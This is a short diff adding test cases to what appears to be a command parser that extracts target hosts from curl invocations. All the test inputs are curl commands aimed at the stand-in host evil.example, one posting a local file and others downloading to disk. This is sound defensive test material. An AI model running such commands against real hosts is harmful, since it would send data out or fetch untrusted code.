@@ -17,6 +17,8 @@ def found(command: str, known=None) -> list[tuple[str, str | None]]:
     ("curl -sSLo out.txt evil.example/x", "evil.example/x"),
     ("curl -XPOST -d @body.json evil.example", "evil.example"),
     ("curl --header 'a: b' --url evil.example", "evil.example"),
+    ("curl --url=evil.example -o out.txt", "evil.example"),
+    ("curl --url='evil.example' -o out.txt", "evil.example"),
     ("curl -- evil.example", "evil.example"),
     ("/usr/bin/curl evil.example", "evil.example"),
     ("env -u X A=1 curl evil.example", "evil.example"),
